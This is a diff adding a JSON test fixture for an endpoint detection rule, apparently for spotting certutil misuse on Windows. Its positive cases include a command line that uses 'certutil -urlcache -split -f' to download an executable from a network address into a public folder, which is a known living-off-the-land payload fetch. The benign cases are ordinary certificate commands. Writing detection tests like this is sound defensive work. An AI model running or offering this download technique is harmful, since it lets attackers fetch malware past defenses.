@@ -1,0 +1,75 @@
+{
+  "rule": "SIQ-WIN-EXEC-015",
+  "fire": [
+    {
+      "name": "urlcache split",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "certutil.exe",
+            "command_line": "certutil.exe -urlcache -split -f http://10.0.0.5/a.exe C:\\Users\\Public\\a.exe",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\certutil.exe"
+          }
+        }
+      ]
+    },
+    {
+      "name": "local file url (simulation)",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "certutil.exe",
+            "command_line": "certutil -urlcache -f file:///C:/siq-sim/source.txt C:\\siq-sim\\copy.txt",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\certutil.exe"
+          }
+        }
+      ]
+    }
+  ],
+  "benign": [
+    {
+      "name": "certificate dump",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "certutil.exe",
+            "command_line": "certutil -dump C:\\certs\\ca.cer",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\certutil.exe"
+          }
+        }
+      ]
+    },
+    {
+      "name": "store listing",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "certutil.exe",
+            "command_line": "certutil -store my",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\certutil.exe"
+          }
+        }
+      ]
+    }
+  ]
+}
